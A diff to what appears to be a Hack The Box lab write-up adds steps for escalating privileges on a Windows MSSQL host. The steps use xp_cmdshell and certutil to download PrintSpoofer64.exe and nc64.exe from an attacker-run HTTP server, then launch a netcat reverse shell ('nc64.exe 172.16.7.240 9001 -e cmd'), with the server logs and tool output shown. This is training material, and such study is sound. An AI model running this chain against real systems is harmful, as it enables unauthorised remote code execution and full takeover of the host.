@@ -756,6 +756,12 @@ SQL>
 
 ```
 
+On kali:
+
+```
+ python3 -m http.server 8000
+```
+
 Downloaded the two files required for printspoofer to work:
 
 ```
@@ -783,7 +789,19 @@ nc64.exe                     100%[==============================================
 2026-11-30 09:00:14 (284 KB/s) - ‘nc64.exe’ saved [45272/45272]
 ```
 
-hosted again from the host with internal
+hosted again from the host with internal network access:
+
+```
+─[htb-student@skills-par01]─[~]
+└──╼ $python3 -m http.server 8000                                                                                   
+Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ...
+172.16.7.60 - - [30/Nov/2026 09:03:38] "GET /PrintSpoofer64.exe HTTP/1.1" 200 -
+172.16.7.60 - - [30/Nov/2026 09:03:38] "GET /PrintSpoofer64.exe HTTP/1.1" 200 -
+172.16.7.60 - - [30/Nov/2026 09:03:58] "GET /nc64.exe HTTP/1.1" 200 -
+172.16.7.60 - - [30/Nov/2026 09:03:58] "GET /nc64.exe HTTP/1.1" 200 -
+
+```
+
 ```
 SQL> exec xp_cmdshell 'certutil.exe -urlcache -split -f http://172.16.7.240:8000/PrintSpoofer64.exe c:\users\public\PrintSpoofer64.exe'
 output                                                                                                                                                                                                                                                            
@@ -811,6 +829,25 @@ SQL> exec xp_cmdshell 'certutil.exe -urlcache -split -f http://172.16.7.240:8000
   b0d8                                                                                                                                                                                                                                                            
 
 CertUtil: -URLCache command completed successfully.                                                                                                                                                                                                               
+
+NULL                                                                                                                                                                                                                                                              
+
+SQL> 
+
+```
+
+starting the 
+```
+SQL> exec xp_cmdshell 'c:\users\public\PrintSpoofer64.exe -c "c:\users\public\nc64.exe 172.16.7.240 9001 -e cmd"'
+output                                                                                                                                                                                                                                                            
+
+---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------   
+
+[+] Found privilege: SeImpersonatePrivilege                                                                                                                                                                                                                       
+
+[+] Named pipe listening...                                                                                                                                                                                                                                       
+
+[+] CreateProcessAsUser() OK                                                                                                                                                                                                                                      
 
 NULL                                                                                                                                                                                                                                                              
 
